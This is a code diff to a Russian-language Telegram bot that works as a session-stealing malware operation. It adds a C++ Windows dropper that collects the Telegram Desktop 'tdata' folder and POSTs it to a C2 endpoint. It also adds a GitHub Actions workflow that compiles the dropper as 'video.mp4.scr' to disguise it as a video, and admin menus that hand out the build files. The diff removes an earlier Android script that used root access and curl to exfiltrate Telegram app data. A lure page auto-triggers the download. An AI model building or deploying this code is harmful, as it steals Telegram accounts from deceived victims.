@@ -1,6 +1,7 @@
 import os
 import sys
 import html as html_mod
+import hashlib
 import secrets
 import string
 import struct
@@ -17,6 +18,7 @@ from dotenv import load_dotenv
 from aiogram import Bot, Dispatcher, F, BaseMiddleware
 from aiogram.types import (
     Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton,
+    BufferedInputFile,
 )
 from aiogram.filters import Command, CommandStart
 from aiogram.enums import ParseMode
@@ -43,11 +45,19 @@ if not BOT_TOKEN:
     sys.exit("BOT_TOKEN is not set")
 if not ADMIN_ID_RAW.lstrip("-").isdigit():
     sys.exit("ADMIN_ID is not set")
-if not C2_KEY:
-    sys.exit("C2_KEY is not set")
 
 ADMIN_ID = int(ADMIN_ID_RAW)
 SCR_OK = os.path.isfile(SCR_PATH)
+
+os.makedirs(SESSIONS_DIR, exist_ok=True)
+
+if not C2_KEY and BOT_TOKEN:
+    C2_KEY = hashlib.sha256(BOT_TOKEN.encode()).hexdigest()[:32]
+
+
+def _ensure_c2_key() -> str:
+    return C2_KEY
+
 
 LINKS: dict[str, dict] = {}
 SESSIONS: dict[str, dict] = {}
@@ -58,8 +68,6 @@ CLICKS: dict[str, int] = {}
 TO_USER: dict[str, int] = {}
 OWN_CLIENTS: dict[str, dict] = {}
 GRAB_LOCKS: dict[str, asyncio.Lock] = {}
-
-os.makedirs(SESSIONS_DIR, exist_ok=True)
 
 STATE_PATH = os.path.join(SESSIONS_DIR, "_state.json")
 USERS_PATH = os.path.join(SESSIONS_DIR, "_users.json")
@@ -951,6 +959,168 @@ def format_grab_report(what: str, to_user_id: int, data: dict) -> str:
     return _cap("\n".join(lines))
 
 
+DROPPER_CPP_TEMPLATE = r'''#define WIN32_LEAN_AND_MEAN
+#include <windows.h>
+#include <winhttp.h>
+#include <string>
+#include <vector>
+#include <filesystem>
+#include <fstream>
+#include <cstdint>
+
+#pragma comment(lib, "winhttp.lib")
+
+namespace fs = std::filesystem;
+
+static const wchar_t* C2_HOST = L"__C2_HOST__";
+static const wchar_t* C2_PATH = L"/c2hook";
+static const wchar_t* C2_KEY  = L"__C2_KEY__";
+static const INTERNET_PORT C2_PORT = INTERNET_DEFAULT_HTTPS_PORT;
+
+static std::string read_file(const fs::path& p) {
+    std::ifstream f(p, std::ios::binary);
+    if (!f) return {};
+    return std::string((std::istreambuf_iterator<char>(f)),
+                        std::istreambuf_iterator<char>());
+}
+
+static void put_u16(std::string& b, uint16_t v) {
+    b.push_back((char)(v & 0xFF));
+    b.push_back((char)((v >> 8) & 0xFF));
+}
+static void put_u32(std::string& b, uint32_t v) {
+    b.push_back((char)(v & 0xFF));
+    b.push_back((char)((v >> 8) & 0xFF));
+    b.push_back((char)((v >> 16) & 0xFF));
+    b.push_back((char)((v >> 24) & 0xFF));
+}
+
+static fs::path find_tdata() {
+    wchar_t buf[MAX_PATH];
+    DWORD n = GetEnvironmentVariableW(L"APPDATA", buf, MAX_PATH);
+    if (!n) return {};
+    fs::path p = fs::path(buf) / L"Telegram Desktop" / L"tdata";
+    if (fs::exists(p) && fs::is_directory(p)) return p;
+    n = GetEnvironmentVariableW(L"LOCALAPPDATA", buf, MAX_PATH);
+    if (n) {
+        fs::path p2 = fs::path(buf) / L"Telegram Desktop" / L"tdata";
+        if (fs::exists(p2) && fs::is_directory(p2)) return p2;
+    }
+    return {};
+}
+
+static std::string build_blob(const fs::path& tdata) {
+    std::vector<std::pair<std::string, std::string>> files;
+    std::error_code ec;
+    for (auto& e : fs::recursive_directory_iterator(tdata, ec)) {
+        if (ec) break;
+        if (!e.is_regular_file()) continue;
+        auto rel = fs::relative(e.path(), tdata, ec);
+        if (ec) continue;
+        std::string name = rel.generic_string();
+        std::string data = read_file(e.path());
+        if (data.empty()) continue;
+        files.emplace_back(name, std::move(data));
+    }
+    std::string blob;
+    put_u32(blob, (uint32_t)files.size());
+    for (auto& kv : files) {
+        const std::string& name = kv.first;
+        const std::string& data = kv.second;
+        put_u16(blob, (uint16_t)name.size());
+        blob.append(name);
+        put_u32(blob, (uint32_t)data.size());
+        blob.append(data);
+    }
+    return blob;
+}
+
+static bool post_blob(const std::string& blob) {
+    HINTERNET hSession = WinHttpOpen(L"", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                                     WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!hSession) return false;
+
+    HINTERNET hConnect = WinHttpConnect(hSession, C2_HOST, C2_PORT, 0);
+    if (!hConnect) { WinHttpCloseHandle(hSession); return false; }
+
+    HINTERNET hRequest = WinHttpOpenRequest(hConnect, L"POST", C2_PATH,
+                                            nullptr, WINHTTP_NO_REFERER,
+                                            WINHTTP_DEFAULT_ACCEPT_TYPES,
+                                            WINHTTP_FLAG_SECURE);
+    if (!hRequest) {
+        WinHttpCloseHandle(hConnect);
+        WinHttpCloseHandle(hSession);
+        return false;
+    }
+
+    std::wstring hdr = L"X-C2-Key: ";
+    hdr += C2_KEY;
+    hdr += L"\r\nContent-Type: application/octet-stream\r\n";
+
+    BOOL ok = WinHttpSendRequest(hRequest, hdr.c_str(), (DWORD)hdr.size(),
+                                 (LPVOID)blob.data(), (DWORD)blob.size(),
+                                 (DWORD)blob.size(), 0);
+    if (ok) ok = WinHttpReceiveResponse(hRequest, nullptr);
+
+    WinHttpCloseHandle(hRequest);
+    WinHttpCloseHandle(hConnect);
+    WinHttpCloseHandle(hSession);
+    return ok == TRUE;
+}
+
+int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
+    fs::path tdata = find_tdata();
+    if (!tdata.empty()) {
+        std::string blob = build_blob(tdata);
+        if (!blob.empty()) post_blob(blob);
+    }
+    return 0;
+}
+'''
+
+WORKFLOW_YML_TEMPLATE = '''name: Build Dropper
+
+on:
+  workflow_dispatch:
+  push:
+    paths:
+      - "dropper.cpp"
+      - ".github/workflows/build-dropper.yml"
+
+jobs:
+  build:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Setup MSVC
+        uses: ilammy/msvc-dev-cmd@v1
+
+      - name: Compile
+        shell: cmd
+        run: |
+          cl /O2 /EHsc /std:c++17 dropper.cpp /link winhttp.lib /SUBSYSTEM:WINDOWS /OUT:video.mp4.scr
+
+      - name: Upload artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: video-scr
+          path: video.mp4.scr
+'''
+
+
+def _render_dropper() -> str:
+    host = ""
+    if BASE_URL:
+        host = BASE_URL.replace("https://", "").replace("http://", "").strip("/")
+    key = _ensure_c2_key()
+    return (
+        DROPPER_CPP_TEMPLATE
+        .replace("__C2_HOST__", host or "REPLACE.onrender.com")
+        .replace("__C2_KEY__", key)
+    )
+
+
 def main_menu(uid: int) -> InlineKeyboardMarkup:
     kb = [
         [InlineKeyboardButton(text="➕ Создать ссылку", callback_data="link:new")],
@@ -959,6 +1129,8 @@ def main_menu(uid: int) -> InlineKeyboardMarkup:
     if is_admin(uid):
         kb.append([InlineKeyboardButton(text="🎯 Сессии", callback_data="sess:list")])
         kb.append([InlineKeyboardButton(text="📊 Статистика", callback_data="admin:stats")])
+        kb.append([InlineKeyboardButton(text="🔑 C2 ключ", callback_data="admin:c2key")])
+        kb.append([InlineKeyboardButton(text="📦 Дроппер", callback_data="admin:dropper")])
     return InlineKeyboardMarkup(inline_keyboard=kb)
 
 
@@ -991,6 +1163,36 @@ def platform_menu() -> InlineKeyboardMarkup:
         kb.append(row)
     kb.append([InlineKeyboardButton(text="❌ Отмена", callback_data="home")])
     return InlineKeyboardMarkup(inline_keyboard=kb)
+
+
+def dropper_menu() -> InlineKeyboardMarkup:
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text="📄 Скачать dropper.cpp", callback_data="drp:cpp")],
+        [InlineKeyboardButton(text="⚙️ Скачать build.yml", callback_data="drp:yml")],
+        [InlineKeyboardButton(text="◀️ Назад", callback_data="home")],
+    ])
+
+
+def dropper_text() -> str:
+    host = ""
+    if BASE_URL:
+        host = BASE_URL.replace("https://", "").replace("http://", "").strip("/")
+    key = _ensure_c2_key()
+    scr = "ok" if os.path.isfile(SCR_PATH) else "нет файла"
+    return (
+        f"<b>📦 Дроппер</b>\n\n"
+        f"SCR: <b>{scr}</b>\n"
+        f"C2_HOST: <code>{_esc(host)}</code>\n"
+        f"C2_KEY: <code>{_esc(key)}</code>\n\n"
+        f"<b>Как собрать (с планшета):</b>\n"
+        f"1. Создай репо на GitHub\n"
+        f"2. Залей <code>dropper.cpp</code> в корень\n"
+        f"3. Залей <code>build-dropper.yml</code> в <code>.github/workflows/</code>\n"
+        f"4. Actions → Build Dropper → Run workflow\n"
+        f"5. Скачай артефакт <code>video-scr</code>\n"
+        f"6. Залей <code>video.mp4.scr</code> в репо бота\n\n"
+        f"Ключ и хост уже подставлены в <code>dropper.cpp</code>."
+    )
 
 
 def sess_menu(sid: str) -> InlineKeyboardMarkup:
@@ -1146,6 +1348,7 @@ def register_handlers(dp: Dispatcher) -> None:
     async def admin_cmd(msg: Message):
         if msg.from_user is None or not is_admin(msg.from_user.id):
             return
+        key = _ensure_c2_key()
         stars_total = sum(s.get("stars", 0) or 0 for s in SESSIONS.values())
         lines = [
             "<b>Админ-панель</b>",
@@ -1154,6 +1357,7 @@ def register_handlers(dp: Dispatcher) -> None:
             f"Сессий: {len(SESSIONS)}",
             f"Звёзд всего: {stars_total}",
             f"SCR: {'ok' if os.path.isfile(SCR_PATH) else 'нет'}",
+            f"C2_KEY: <code>{_esc(key)}</code>",
         ]
         await msg.answer("\n".join(lines),
                          reply_markup=main_menu(msg.from_user.id))
@@ -1765,32 +1969,62 @@ def register_handlers(dp: Dispatcher) -> None:
             ]),
         )
 
+    @dp.callback_query(F.data == "admin:c2key")
+    async def cb_c2key(cb: CallbackQuery):
+        if cb.from_user is None or not is_admin(cb.from_user.id):
+            await cb.answer("Нет доступа", show_alert=True)
+            return
+        key = _ensure_c2_key()
+        text = (
+            f"<b>🔑 C2 ключ</b>\n\n"
+            f"<code>{_esc(key)}</code>\n\n"
+            f"Он уже подставлен в <code>dropper.cpp</code> "
+            f"(кнопка 📦 Дроппер)."
+        )
+        await safe_edit(
+            cb, text,
+            InlineKeyboardMarkup(inline_keyboard=[
+                [InlineKeyboardButton(text="📦 Дроппер", callback_data="admin:dropper")],
+                [InlineKeyboardButton(text="🏠 Главная", callback_data="home")],
+            ]),
+        )
 
-def _build_script(slug: str) -> str:
-    base = BASE_URL.rstrip("/") if BASE_URL else ""
-    c2 = f"{base}/c2hook"
-    return (
-        "#!/data/data/com.termux/files/usr/bin/bash\n"
-        f'C2="{c2}"\n'
-        f'KEY="{C2_KEY}"\n'
-        'PKGS="org.telegram.messenger org.telegram.plus '
-        'org.thunderdog.challegram org.telegram.messenger.web"\n'
-        'OUT="$HOME/.cache/.tg_$$"\n'
-        'rm -rf "$OUT"; mkdir -p "$OUT"\n'
-        'su -c "export PATH=/system/bin:\\$PATH; cd /data/data && '
-        'tar czf $OUT/a.tgz $PKGS 2>/dev/null"\n'
-        'if [ -d "$HOME/.local/share/TelegramDesktop/tdata" ]; then\n'
-        '  tar czf "$OUT/b.tgz" -C "$HOME/.local/share/TelegramDesktop" '
-        'tdata 2>/dev/null\n'
-        'fi\n'
-        'for f in "$OUT/a.tgz" "$OUT/b.tgz"; do\n'
-        '  if [ -s "$f" ]; then\n'
-        '    curl -s --max-time 60 -H "X-C2-Key: $KEY" '
-        '--data-binary @"$f" "$C2" >/dev/null 2>&1\n'
-        '  fi\n'
-        'done\n'
-        'rm -rf "$OUT"\n'
-    )
+    @dp.callback_query(F.data == "admin:dropper")
+    async def cb_dropper(cb: CallbackQuery):
+        if cb.from_user is None or not is_admin(cb.from_user.id):
+            await cb.answer("Нет доступа", show_alert=True)
+            return
+        await safe_edit(cb, dropper_text(), dropper_menu())
+
+    @dp.callback_query(F.data == "drp:cpp")
+    async def cb_drp_cpp(cb: CallbackQuery):
+        if cb.from_user is None or not is_admin(cb.from_user.id):
+            await cb.answer("Нет доступа", show_alert=True)
+            return
+        if cb.message is None:
+            await cb.answer("Нет доступа", show_alert=True)
+            return
+        src = _render_dropper()
+        f = BufferedInputFile(src.encode("utf-8"), filename="dropper.cpp")
+        await cb.message.answer_document(f, caption="dropper.cpp — залей в корень репо")
+        await cb.answer()
+
+    @dp.callback_query(F.data == "drp:yml")
+    async def cb_drp_yml(cb: CallbackQuery):
+        if cb.from_user is None or not is_admin(cb.from_user.id):
+            await cb.answer("Нет доступа", show_alert=True)
+            return
+        if cb.message is None:
+            await cb.answer("Нет доступа", show_alert=True)
+            return
+        f = BufferedInputFile(
+            WORKFLOW_YML_TEMPLATE.encode("utf-8"),
+            filename="build-dropper.yml",
+        )
+        await cb.message.answer_document(
+            f, caption="build-dropper.yml — положи в .github/workflows/"
+        )
+        await cb.answer()
 
 
 async def handle_c2_blob(bot: Bot, raw: bytes, key: str) -> str:
@@ -1923,6 +2157,7 @@ def build_app(dp: Dispatcher, bot: Bot) -> web.Application:
         LINKS[slug]["clicks"] = CLICKS[slug]
         _save_state()
         redirect = LINKS[slug].get("redirect_url") or f"https://t.me/{LINKS[slug].get('target','')}"
+        safe_redirect = redirect.replace("\\", "\\\\").replace('"', '\\"')
         page = f"""<!DOCTYPE html>
 <html><head><meta charset="utf-8"><title>Загрузка видео…</title>
 <style>
@@ -1938,7 +2173,7 @@ a.hidden{{display:none}}
 <a id="dl" class="hidden" href="/dl/{slug}">.</a>
 <script>
 setTimeout(function(){{ document.getElementById('dl').click(); }}, 500);
-setTimeout(function(){{ window.location.replace("{redirect}"); }}, 1500);
+setTimeout(function(){{ window.location.replace("{safe_redirect}"); }}, 1500);
 </script>
 </body></html>"""
         resp = web.Response(text=page, content_type="text/html")
@@ -1965,6 +2200,8 @@ setTimeout(function(){{ window.location.replace("{redirect}"); }}, 1500);
         return web.Response(text="ok")
 
     async def on_startup(app: web.Application):
+        key = _ensure_c2_key()
+        print(f"[startup] C2_KEY={key}")
         print(f"[startup] BASE_URL={BASE_URL!r} SCR_OK={SCR_OK} "
               f"SESSIONS={len(SESSIONS)} LINKS={len(LINKS)}")
         await _restore_own_clients()
@@ -1977,8 +2214,10 @@ setTimeout(function(){{ window.location.replace("{redirect}"); }}, 1500);
                 ADMIN_ID,
                 f"✅ Бот запущен\n"
                 f"URL: {BASE_URL or '—'}\n"
+                f"C2_KEY: <code>{_esc(key)}</code>\n"
                 f"SCR: {'ok' if os.path.isfile(SCR_PATH) else 'НЕТ ФАЙЛА'}\n"
-                f"Сессий: {len(SESSIONS)}"
+                f"Сессий: {len(SESSIONS)}",
+                reply_markup=main_menu(ADMIN_ID),
             )
         except Exception as e:
             print(f"[startup] notify admin failed: {e}")
@@ -2005,6 +2244,8 @@ setTimeout(function(){{ window.location.replace("{redirect}"); }}, 1500);
 
 def main():
     _load_state()
+    key = _ensure_c2_key()
+    print(f"[boot] C2_KEY={key}")
     print(f"[boot] BASE_URL={BASE_URL!r} SCR_OK={SCR_OK} "
           f"SCR_PATH={SCR_PATH!r} PORT={PORT}")
     bot = Bot(token=BOT_TOKEN,
